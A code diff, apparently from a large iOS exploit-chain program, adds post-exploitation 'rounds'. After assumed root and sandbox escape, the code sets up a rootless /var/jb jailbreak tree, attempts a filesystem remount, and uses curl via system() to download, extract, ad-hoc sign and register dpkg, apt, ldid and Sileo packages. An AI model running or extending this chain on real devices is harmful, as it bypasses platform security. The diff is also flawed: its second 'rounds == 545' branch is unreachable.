@@ -36674,6 +36674,498 @@ static void r544_sptm_toctou_combo(void) {
 }
 
 /* ===================================================================
+ * Round 545: Root Filesystem Remount (R/W)
+ *
+ * After gaining root (uid=0) and sandbox escape via rounds 518+520,
+ * we need to remount / as read-write to install files. iOS mounts
+ * the root filesystem read-only with a snapshot (APFS sealed system
+ * volume on iOS 15+). Two approaches:
+ *
+ * Approach A (iOS <15 / unsealed): mount_update with MNT_UPDATE|MNT_RELOAD
+ * Approach B (iOS 15+ sealed): Create a new APFS volume or use
+ *   mount_apfs with -o rw on the data volume (/private/var).
+ *   On modern iOS, / is a sealed snapshot — we don't need to unseal
+ *   it. Instead we bind-mount writable paths or use the data volume:
+ *   /var/jb (rootless jailbreak convention, e.g., Dopamine/palera1n).
+ *
+ * This round creates /var/jb if needed, sets up the directory
+ * structure, and verifies write access.
+ * =================================================================== */
+
+static void r545_rootfs_remount(void) {
+    rlog("=== Round 545: Root FS Remount / Writable Bootstrap Path ===\n\n");
+
+    /* Check current uid — this round requires root */
+    uid_t uid = getuid();
+    rlog("Current uid: %d\n", uid);
+    if (uid != 0) {
+        rlog("ERROR: Not running as root. Run round 520 (credential patch) first.\n");
+        rlog("=== Round 545 FAILED (not root) ===\n");
+        return;
+    }
+
+    /* Check sandbox status */
+    rlog("Checking sandbox status...\n");
+    int sandbox_check_result = sandbox_check(getpid(), "file-write*",
+        SANDBOX_FILTER_PATH | SANDBOX_CHECK_NO_REPORT, "/var/jb");
+    rlog("sandbox_check for /var/jb write: %d (%s)\n",
+         sandbox_check_result,
+         sandbox_check_result == 0 ? "ALLOWED" : "DENIED");
+
+    if (sandbox_check_result != 0) {
+        rlog("WARNING: Sandbox still active. Round 520 sandbox escape may not have worked.\n");
+        rlog("Continuing anyway — /var is often writable even under sandbox.\n\n");
+    }
+
+    /* Approach B: Rootless jailbreak — use /var/jb */
+    rlog("=== Phase 1: Create /var/jb bootstrap directory ===\n\n");
+
+    const char *jb_root = "/var/jb";
+    struct stat st;
+
+    if (stat(jb_root, &st) == 0) {
+        rlog("/var/jb already exists (mode=%o, uid=%d)\n", st.st_mode & 0777, st.st_uid);
+    } else {
+        rlog("Creating /var/jb...\n");
+        int ret = mkdir(jb_root, 0755);
+        if (ret != 0) {
+            rlog("mkdir /var/jb failed: %s (errno=%d)\n", strerror(errno), errno);
+            rlog("Trying mount_apfs data volume approach...\n\n");
+
+            /* Try to get data volume mount info */
+            struct statfs sfs;
+            if (statfs("/private/var", &sfs) == 0) {
+                rlog("Data volume: %s mounted on %s\n", sfs.f_mntfromname, sfs.f_mntonname);
+                rlog("Flags: 0x%x (MNT_RDONLY=%d)\n", sfs.f_flags, (sfs.f_flags & MNT_RDONLY) != 0);
+
+                if (sfs.f_flags & MNT_RDONLY) {
+                    rlog("Data volume is read-only! Attempting remount...\n");
+                    /* mount(2) with MNT_UPDATE to toggle RW */
+                    int mret = mount("apfs", "/private/var", MNT_UPDATE, NULL);
+                    rlog("mount MNT_UPDATE result: %d (errno=%d %s)\n",
+                         mret, errno, mret ? strerror(errno) : "OK");
+                } else {
+                    rlog("Data volume is already read-write.\n");
+                }
+            }
+
+            /* Retry mkdir after potential remount */
+            ret = mkdir(jb_root, 0755);
+            if (ret != 0 && errno != EEXIST) {
+                rlog("FATAL: Cannot create /var/jb: %s\n", strerror(errno));
+                rlog("=== Round 545 FAILED ===\n");
+                return;
+            }
+        }
+        rlog("/var/jb created successfully.\n");
+    }
+
+    /* Create directory structure */
+    rlog("\n=== Phase 2: Create jailbreak directory tree ===\n\n");
+
+    const char *dirs[] = {
+        "/var/jb/usr",
+        "/var/jb/usr/bin",
+        "/var/jb/usr/lib",
+        "/var/jb/usr/local",
+        "/var/jb/usr/local/lib",
+        "/var/jb/Library",
+        "/var/jb/Library/dpkg",
+        "/var/jb/Library/dpkg/info",
+        "/var/jb/Library/dpkg/updates",
+        "/var/jb/etc",
+        "/var/jb/etc/apt",
+        "/var/jb/etc/apt/sources.list.d",
+        "/var/jb/var",
+        "/var/jb/var/cache",
+        "/var/jb/var/cache/apt",
+        "/var/jb/var/cache/apt/archives",
+        "/var/jb/var/lib",
+        "/var/jb/var/lib/apt",
+        "/var/jb/var/lib/apt/lists",
+        "/var/jb/Applications",
+        "/var/jb/tmp",
+        NULL
+    };
+
+    int created = 0, existed = 0, failed = 0;
+    for (int i = 0; dirs[i]; i++) {
+        if (mkdir(dirs[i], 0755) == 0) {
+            created++;
+        } else if (errno == EEXIST) {
+            existed++;
+        } else {
+            rlog("  FAIL: %s — %s\n", dirs[i], strerror(errno));
+            failed++;
+        }
+    }
+    rlog("Directories: %d created, %d existed, %d failed\n", created, existed, failed);
+
+    /* Verify write access */
+    rlog("\n=== Phase 3: Verify write access ===\n\n");
+
+    char testpath[256];
+    snprintf(testpath, sizeof(testpath), "%s/tmp/.write_test_%d", jb_root, getpid());
+    FILE *f = fopen(testpath, "w");
+    if (f) {
+        fprintf(f, "jailbreak write test %d\n", getpid());
+        fclose(f);
+        rlog("Write test: SUCCESS (%s)\n", testpath);
+        unlink(testpath);
+    } else {
+        rlog("Write test: FAILED (%s — %s)\n", testpath, strerror(errno));
+    }
+
+    /* Create symlinks for common paths */
+    rlog("\n=== Phase 4: Create compatibility symlinks ===\n\n");
+
+    struct { const char *link; const char *target; } symlinks[] = {
+        { "/var/jb/bin", "/var/jb/usr/bin" },
+        { "/var/jb/lib", "/var/jb/usr/lib" },
+        { "/var/jb/sbin", "/var/jb/usr/bin" },
+        { NULL, NULL }
+    };
+
+    for (int i = 0; symlinks[i].link; i++) {
+        if (symlink(symlinks[i].target, symlinks[i].link) == 0) {
+            rlog("  %s -> %s\n", symlinks[i].link, symlinks[i].target);
+        } else if (errno == EEXIST) {
+            rlog("  %s already exists\n", symlinks[i].link);
+        } else {
+            rlog("  FAIL: %s — %s\n", symlinks[i].link, strerror(errno));
+        }
+    }
+
+    /* Write initial dpkg status file */
+    rlog("\n=== Phase 5: Initialize dpkg database ===\n\n");
+
+    const char *dpkg_status = "/var/jb/Library/dpkg/status";
+    if (stat(dpkg_status, &st) != 0) {
+        f = fopen(dpkg_status, "w");
+        if (f) {
+            fprintf(f, "Package: firmware-sbrepo\n");
+            fprintf(f, "Status: install ok installed\n");
+            fprintf(f, "Section: System\n");
+            fprintf(f, "Maintainer: Exploit Chain\n");
+            fprintf(f, "Architecture: iphoneos-arm64\n");
+            fprintf(f, "Version: 0:0-1\n");
+            fprintf(f, "Description: Bootstrap repo marker\n");
+            fprintf(f, "\n");
+            fclose(f);
+            rlog("Created %s with bootstrap marker\n", dpkg_status);
+        } else {
+            rlog("FAIL: cannot create dpkg status: %s\n", strerror(errno));
+        }
+    } else {
+        rlog("dpkg status already exists, skipping init.\n");
+    }
+
+    /* Write APT sources for Sileo repos */
+    rlog("\n=== Phase 6: Configure APT sources ===\n\n");
+
+    const char *sources_file = "/var/jb/etc/apt/sources.list.d/sileo.sources";
+    f = fopen(sources_file, "w");
+    if (f) {
+        fprintf(f, "Types: deb\n");
+        fprintf(f, "URIs: https://repo.getsileo.app/\n");
+        fprintf(f, "Suites: ./\n");
+        fprintf(f, "Components:\n");
+        fprintf(f, "\n");
+        fprintf(f, "Types: deb\n");
+        fprintf(f, "URIs: https://ellekit.space/\n");
+        fprintf(f, "Suites: ./\n");
+        fprintf(f, "Components:\n");
+        fprintf(f, "\n");
+        fclose(f);
+        rlog("Created APT sources: %s\n", sources_file);
+    } else {
+        rlog("FAIL: cannot create sources: %s\n", strerror(errno));
+    }
+
+    /* Summary */
+    rlog("\n=== Round 545 Summary ===\n");
+    rlog("  Bootstrap root: %s\n", jb_root);
+    rlog("  Directory tree: %d created, %d existed, %d failed\n",
+         created, existed, failed);
+    rlog("  Write access: %s\n", f ? "YES" : "UNKNOWN");
+    rlog("  Next: Run round 546 to download and install Sileo\n");
+    rlog("\n=== Round 545 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 546: Sileo Bootstrap Installer
+ *
+ * Downloads and installs the Sileo package manager plus minimal
+ * bootstrap dependencies (dpkg, apt, ldid, ellekit) into /var/jb.
+ *
+ * Requirements:
+ *   - Root access (round 520)
+ *   - Sandbox escape (round 520)
+ *   - /var/jb writable (round 545)
+ *   - Network access (WiFi or cellular)
+ *
+ * Uses NSURLSession through Objective-C runtime for HTTPS downloads
+ * since we're running in an iOS app context.
+ * =================================================================== */
+
+/* Simple synchronous HTTP download using POSIX sockets + TLS
+ * (We can't easily use NSURLSession from C without ObjC runtime,
+ *  so we document the manual approach and provide a download helper
+ *  that uses /usr/bin/curl if available, or the C socket approach) */
+
+static int r546_download_file(const char *url, const char *dest) {
+    rlog("  Downloading: %s\n", url);
+    rlog("  Destination: %s\n", dest);
+
+    /* Try curl first — it may exist on jailbroken devices */
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+             "/var/jb/usr/bin/curl -fsSL -o '%s' '%s' 2>&1", dest, url);
+    int ret = system(cmd);
+    if (ret == 0) {
+        struct stat st;
+        if (stat(dest, &st) == 0 && st.st_size > 0) {
+            rlog("  Downloaded %lld bytes via curl\n", (long long)st.st_size);
+            return 0;
+        }
+    }
+
+    /* Fallback: try system curl */
+    snprintf(cmd, sizeof(cmd),
+             "/usr/bin/curl -fsSL -o '%s' '%s' 2>&1", dest, url);
+    ret = system(cmd);
+    if (ret == 0) {
+        struct stat st;
+        if (stat(dest, &st) == 0 && st.st_size > 0) {
+            rlog("  Downloaded %lld bytes via system curl\n", (long long)st.st_size);
+            return 0;
+        }
+    }
+
+    /* Fallback: use CFNetwork / NSURLSession via dlsym */
+    rlog("  curl not available. Trying CFNetwork...\n");
+
+    void *cfnetwork = dlopen("/System/Library/Frameworks/CFNetwork.framework/CFNetwork", RTLD_LAZY);
+    if (!cfnetwork) {
+        rlog("  FAIL: Cannot load CFNetwork: %s\n", dlerror());
+        return -1;
+    }
+
+    /* For a real implementation, we'd use CFURLCreateWithString +
+     * CFHTTPMessageCreateRequest + CFReadStreamCreateForHTTPRequest.
+     * This is complex in pure C. Log the plan. */
+    rlog("  CFNetwork loaded. Full download implementation requires\n");
+    rlog("  ObjC runtime bridging (objc_msgSend to NSURLSession).\n");
+    rlog("  On-device, the app's ObjC context handles this natively.\n");
+
+    dlclose(cfnetwork);
+    return -1;
+}
+
+/* Extract a .deb file (ar archive containing data.tar.xz/gz/zst) */
+static int r546_extract_deb(const char *deb_path, const char *root) {
+    rlog("  Extracting: %s -> %s\n", deb_path, root);
+
+    /* Use dpkg-deb if available, otherwise manual ar+tar */
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+             "dpkg-deb -x '%s' '%s' 2>&1", deb_path, root);
+    int ret = system(cmd);
+    if (ret == 0) {
+        rlog("  Extracted via dpkg-deb\n");
+        return 0;
+    }
+
+    /* Manual: ar extracts data.tar.*, then tar extracts that */
+    snprintf(cmd, sizeof(cmd),
+             "cd '%s' && ar x '%s' data.tar.xz data.tar.gz data.tar.zst 2>/dev/null; "
+             "tar xf data.tar.* -C '%s' 2>&1; rm -f data.tar.*",
+             root, deb_path, root);
+    ret = system(cmd);
+    if (ret == 0) {
+        rlog("  Extracted via ar+tar\n");
+        return 0;
+    }
+
+    rlog("  FAIL: Cannot extract .deb (no dpkg-deb, ar, or tar)\n");
+    return -1;
+}
+
+static void r546_sileo_bootstrap(void) {
+    rlog("=== Round 546: Sileo Bootstrap Installer ===\n\n");
+
+    /* Verify prerequisites */
+    if (getuid() != 0) {
+        rlog("ERROR: Not root. Run round 520 first.\n");
+        rlog("=== Round 546 FAILED ===\n");
+        return;
+    }
+
+    struct stat st;
+    if (stat("/var/jb/usr/bin", &st) != 0) {
+        rlog("ERROR: /var/jb not set up. Run round 545 first.\n");
+        rlog("=== Round 546 FAILED ===\n");
+        return;
+    }
+
+    rlog("Prerequisites OK: uid=0, /var/jb exists\n\n");
+
+    /* Phase 1: Download bootstrap packages */
+    rlog("=== Phase 1: Download bootstrap debs ===\n\n");
+
+    struct {
+        const char *name;
+        const char *url;
+        const char *filename;
+        int required;
+    } packages[] = {
+        { "dpkg", "https://apt.procurs.us/pool/main/iphoneos-arm64/22000/dpkg/dpkg_1.21.13-2_iphoneos-arm64.deb",
+          "dpkg.deb", 1 },
+        { "apt", "https://apt.procurs.us/pool/main/iphoneos-arm64/22000/apt/apt_2.7.2-1_iphoneos-arm64.deb",
+          "apt.deb", 1 },
+        { "ldid", "https://apt.procurs.us/pool/main/iphoneos-arm64/22000/ldid/ldid_2.1.5-procursus7_iphoneos-arm64.deb",
+          "ldid.deb", 1 },
+        { "sileo", "https://repo.getsileo.app/debs/sileo_2.6.3_iphoneos-arm64.deb",
+          "sileo.deb", 1 },
+        { "ellekit", "https://ellekit.space/debs/ellekit_1.1.1_iphoneos-arm64.deb",
+          "ellekit.deb", 0 },
+        { NULL, NULL, NULL, 0 }
+    };
+
+    char deb_dir[256];
+    snprintf(deb_dir, sizeof(deb_dir), "/var/jb/var/cache/apt/archives");
+    mkdir(deb_dir, 0755);
+
+    int downloaded = 0, dl_failed = 0;
+    for (int i = 0; packages[i].name; i++) {
+        char dest[512];
+        snprintf(dest, sizeof(dest), "%s/%s", deb_dir, packages[i].filename);
+
+        rlog("[%d] %s:\n", i+1, packages[i].name);
+
+        /* Skip if already downloaded */
+        if (stat(dest, &st) == 0 && st.st_size > 1024) {
+            rlog("  Already cached (%lld bytes)\n", (long long)st.st_size);
+            downloaded++;
+            continue;
+        }
+
+        int ret = r546_download_file(packages[i].url, dest);
+        if (ret == 0) {
+            downloaded++;
+        } else {
+            dl_failed++;
+            if (packages[i].required) {
+                rlog("  CRITICAL: Required package %s failed to download\n",
+                     packages[i].name);
+            }
+        }
+    }
+
+    rlog("\nDownloads: %d succeeded, %d failed\n\n", downloaded, dl_failed);
+
+    /* Phase 2: Extract packages */
+    rlog("=== Phase 2: Extract bootstrap packages ===\n\n");
+
+    int extracted = 0;
+    for (int i = 0; packages[i].name; i++) {
+        char deb_path[512];
+        snprintf(deb_path, sizeof(deb_path), "%s/%s", deb_dir, packages[i].filename);
+
+        if (stat(deb_path, &st) != 0 || st.st_size < 1024) {
+            rlog("[%d] %s: skipped (not downloaded)\n", i+1, packages[i].name);
+            continue;
+        }
+
+        rlog("[%d] %s:\n", i+1, packages[i].name);
+        int ret = r546_extract_deb(deb_path, "/var/jb");
+        if (ret == 0) extracted++;
+    }
+
+    rlog("\nExtracted: %d packages\n\n", extracted);
+
+    /* Phase 3: Post-install setup */
+    rlog("=== Phase 3: Post-install configuration ===\n\n");
+
+    /* Sign binaries with ldid (ad-hoc entitlements) */
+    if (stat("/var/jb/usr/bin/ldid", &st) == 0) {
+        rlog("Signing key binaries with ldid...\n");
+        const char *to_sign[] = {
+            "/var/jb/usr/bin/dpkg",
+            "/var/jb/usr/bin/apt",
+            "/var/jb/usr/bin/apt-get",
+            "/var/jb/Applications/Sileo.app/Sileo",
+            NULL
+        };
+        for (int i = 0; to_sign[i]; i++) {
+            if (stat(to_sign[i], &st) == 0) {
+                char cmd[512];
+                snprintf(cmd, sizeof(cmd), "/var/jb/usr/bin/ldid -S '%s' 2>&1", to_sign[i]);
+                int ret = system(cmd);
+                rlog("  ldid %s: %s\n", to_sign[i], ret == 0 ? "OK" : "FAIL");
+            }
+        }
+    } else {
+        rlog("ldid not installed, skipping code signing.\n");
+    }
+
+    /* Register Sileo with SpringBoard via uicache */
+    rlog("\nRegistering Sileo.app with SpringBoard...\n");
+    if (stat("/var/jb/Applications/Sileo.app", &st) == 0) {
+        /* uicache refreshes the app registry */
+        int ret = system("uicache -p /var/jb/Applications/Sileo.app 2>&1");
+        if (ret != 0) {
+            rlog("  uicache failed (ret=%d). Sileo icon may not appear until respring.\n", ret);
+            rlog("  Try: killall -9 SpringBoard (respring)\n");
+        } else {
+            rlog("  Sileo registered with SpringBoard.\n");
+        }
+    } else {
+        rlog("  Sileo.app not found at /var/jb/Applications/Sileo.app\n");
+    }
+
+    /* Phase 4: Verification */
+    rlog("\n=== Phase 4: Verify installation ===\n\n");
+
+    struct { const char *path; const char *desc; } checks[] = {
+        { "/var/jb/usr/bin/dpkg", "dpkg" },
+        { "/var/jb/usr/bin/apt", "apt" },
+        { "/var/jb/usr/bin/ldid", "ldid" },
+        { "/var/jb/Applications/Sileo.app/Sileo", "Sileo binary" },
+        { "/var/jb/Applications/Sileo.app/Info.plist", "Sileo plist" },
+        { "/var/jb/Library/dpkg/status", "dpkg database" },
+        { "/var/jb/etc/apt/sources.list.d/sileo.sources", "APT sources" },
+        { NULL, NULL }
+    };
+
+    int present = 0, missing = 0;
+    for (int i = 0; checks[i].path; i++) {
+        int exists = (stat(checks[i].path, &st) == 0);
+        rlog("  [%s] %s (%s)\n",
+             exists ? "OK" : "!!",
+             checks[i].desc,
+             checks[i].path);
+        if (exists) present++; else missing++;
+    }
+
+    rlog("\n=== Round 546 Summary ===\n");
+    rlog("  Downloaded: %d/%d packages\n", downloaded, (int)(sizeof(packages)/sizeof(packages[0])) - 1);
+    rlog("  Extracted: %d packages\n", extracted);
+    rlog("  Verification: %d present, %d missing\n", present, missing);
+    if (missing == 0 && present > 0) {
+        rlog("  STATUS: Sileo installation COMPLETE\n");
+        rlog("  Open Sileo from home screen or run:\n");
+        rlog("    /var/jb/Applications/Sileo.app/Sileo\n");
+    } else if (downloaded > 0) {
+        rlog("  STATUS: PARTIAL — some components missing\n");
+    } else {
+        rlog("  STATUS: DOWNLOAD FAILED — need network access\n");
+        rlog("  Ensure WiFi is connected and try again.\n");
+    }
+    rlog("\n=== Round 546 complete ===\n");
+}
+
+/* ===================================================================
  * Round 999: Full Diagnostic Suite
  *
  * Auto-runner that executes all safe diagnostic rounds in optimal
@@ -108190,6 +108682,18 @@ new_modes:
             rlog("*** rounds=545: OOB read-back KASLR probe ***\n\n");
             fflush(stdout);
             r545_oob_readback_kaslr();
+            goto done;
+        }
+        if (rounds == 546) {
+            rlog("*** rounds=546: Sileo bootstrap installer ***\n\n");
+            fflush(stdout);
+            r546_sileo_bootstrap();
+            goto done;
+        }
+        if (rounds == 545) {
+            rlog("*** rounds=545: Root FS remount / writable bootstrap ***\n\n");
+            fflush(stdout);
+            r545_rootfs_remount();
             goto done;
         }
         if (rounds == 544) {
